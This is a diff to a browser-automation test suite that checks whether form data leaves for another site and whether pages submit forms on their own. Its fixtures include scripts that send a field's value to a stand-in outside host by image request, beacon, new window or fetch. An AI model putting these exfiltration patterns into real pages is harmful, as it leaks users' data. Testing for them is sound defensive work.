@@ -4,6 +4,7 @@ import type { Chrome } from '../../src/browser/chrome/chrome.ts';
 import { Tab } from '../../src/browser/page/tab.ts';
 import type { FormFacts, FormField } from '../../src/browser/types.ts';
 import { systemClock } from '../../src/clock.ts';
+import { XinuError } from '../../src/errors.ts';
 import { type ChromeLab, Ends, chromeLab, noChrome } from '../support/chrome-lab.ts';
 
 const SITE = 'https://www.example.com';
@@ -124,19 +125,19 @@ const FIXTURES: Fixture[] = [
     ],
   },
   {
-    what: 'a form in a frame of the same site, and one of another',
+    what: 'a form in a frame of another site, beside a smaller one in a frame of this site',
     body: `<h1>Apply</h1><iframe src="/inner" title=One></iframe><iframe src="${OTHER}/inner" title=Two></iframe>`,
     more: {
       '/inner': form('<label>Name of the company <input name=co></label>'),
       'shop.example.net/inner': form(
-        '<label>Money raised <input name=raised maxlength=12></label><button>Next</button>',
+        '<label>Money raised <input name=raised maxlength=12></label><label>Year <input name=y></label><button>Next</button>',
       ),
     },
     fields: [
-      { label: 'Name of the company', frameOrigin: SITE },
       { label: 'Money raised', frameOrigin: OTHER, maxLength: 12 },
+      { label: 'Year', frameOrigin: OTHER },
     ],
-    about: { sendsTo: [OTHER, SITE], documents: [SITE, OTHER] },
+    about: { sendsTo: [OTHER], doubt: 'other_site' },
     sends: ['Next'],
   },
   {
@@ -240,7 +241,10 @@ describe('what a form asks', { skip: noChrome }, () => {
     const s = await tab.snapshot();
     const ref = tab.locate({ role: 'button', name: 'Send' })[0]?.ref ?? assert.fail('no button');
     await tab.judgedNow(s.snapshotId, { kind: 'click', ref });
-    await tab.act(s.snapshotId, { kind: 'click', ref }, [], undefined, to);
+    await tab.act(s.snapshotId, { kind: 'click', ref }, [], undefined, {
+      ...(to === undefined ? {} : { to }),
+      sends: true,
+    });
     return tab;
   };
   /** A page that sends its form itself: `(body)` runs with all that stands in it. */
@@ -262,7 +266,7 @@ describe('what a form asks', { skip: noChrome }, () => {
       got.along.map((a) => a.name),
       ['campaign'],
     );
-    assert.doesNotMatch(JSON.stringify(got), /spring/, 'its value is told by its digest alone');
+    assert.equal(got.along[0]?.text, 'spring');
     assert.deepEqual(got.loose, ['trap']);
     assert.deepEqual([got.sendsAt[0], got.unread], [`POST ${SITE}/send`, 0]);
 
@@ -283,7 +287,7 @@ describe('what a form asks', { skip: noChrome }, () => {
       [
         'a form that failed, beside a count that did not',
         "fetch('/fails', { method: 'POST', body }).then(() => fetch('/counts', { method: 'POST', body: '1' }))",
-        { pressed: 'seen', status: 500 },
+        { pressed: 'unsure', status: undefined },
       ],
       [
         'a count alone',
@@ -310,17 +314,68 @@ describe('what a form asks', { skip: noChrome }, () => {
       ['a request of the page', byScript(`fetch('${elsewhere}', { method: 'POST', body, mode: 'no-cors' })`)],
       ['a beacon', byScript(`navigator.sendBeacon('${elsewhere}', body)`)],
       ['an address with it in', byScript(`location.href = '${elsewhere}?' + body`)],
+      ['a picture with it in code', byScript(`new Image().src = '${elsewhere}?x=' + btoa(this.n.value)`)],
+      ['a new window', byScript(`window.open('${elsewhere}?' + body)`)],
     ];
     for (const [n, [what, body]] of ways.entries()) {
       x.web.set(`/way/${n}`, { body });
       const got = await (await press(`/way/${n}`, [SITE])).form();
       assert.equal(x.web.hits('/take'), 0, what);
-      assert.deepEqual([got.pressed, got.strayed], ['unsure', 'shop.example.net'], what);
+      // Only what the site had already, before it led on, has left the page.
+      const is = n === 0 ? 'unsure' : 'held';
+      assert.deepEqual([got.pressed, got.strayed], [is, 'shop.example.net'], what);
+      if (is === 'held') assert.deepEqual(got.wanted, [OTHER], what);
     }
     // To those who are on the sheet it goes as ever.
     x.web.set('/way/on', { body: named('').replace('/send', '/leads') });
     await press('/way/on', [SITE, OTHER]);
     assert.equal(x.web.hits('/take'), 1);
+  });
+
+  test('press.to: nothing that is filled in sends the form, however the page goes about it', async () => {
+    const eager: [string, string][] = [
+      ['it asks for its form to be sent', 'this.form.requestSubmit()'],
+      ['it sends its form past every listener', 'this.form.submit()'],
+      ['it goes on with what stands in it', "location.href = '/send?n=' + encodeURIComponent(this.value)"],
+    ];
+    for (const [n, [what, does]] of eager.entries()) {
+      x.web.set(`/eager/${n}`, {
+        body: form(`<label>Name <input name=n oninput="${does}"></label><button>Send</button>`),
+      });
+      const before = x.web.hits('/send');
+      const tab = await opened(`/eager/${n}`);
+      const s = await tab.snapshot();
+      const ref = tab.locate({ role: 'textbox', name: 'Name' })[0]?.ref ?? assert.fail('no field');
+      const act = { kind: 'type', ref, text: 'Robin Lark', replace: true } as const;
+      await tab.judgedNow(s.snapshotId, act);
+      await assert.rejects(
+        tab.act(s.snapshotId, act, [], undefined, { to: [SITE] }),
+        (e: unknown) => e instanceof XinuError && e.details?.['sendsItself'] === true,
+        what,
+      );
+      assert.equal(x.web.hits('/send'), before, what);
+      // Once the owner goes on in it by hand, it goes as ever.
+      await tab.letGo();
+      await tab.page.evaluate('document.forms[0]?.submit()');
+      await tab.page.waitForURL(`${SITE}/send*`);
+      assert.equal(x.web.hits('/send'), before + 1, what);
+    }
+  });
+
+  test('form.facts: parts that say nothing of what they send, and a search beside the form', async () => {
+    x.web.set('/parts', {
+      body: named(`<button type=button aria-pressed=false>Yearly</button><x-pick name=p></x-pick>
+        <script>customElements.define('x-pick', class extends HTMLElement { static formAssociated = true })</script>`),
+    });
+    assert.ok((await (await opened('/parts')).form()).unread >= 2);
+    x.web.set('/beside', {
+      body: `<form role=search action=/found><input type=search name=q aria-label=Search><button>Search</button></form>${named('')}`,
+    });
+    const got = await (await opened('/beside')).form();
+    assert.deepEqual(
+      [got.fields.map((f) => f.label), got.controls.map((c) => c.name), got.doubt],
+      [['Name'], ['Send'], undefined],
+    );
   });
 
   test('form.facts: what the form itself has sent, and a print of the page', async () => {
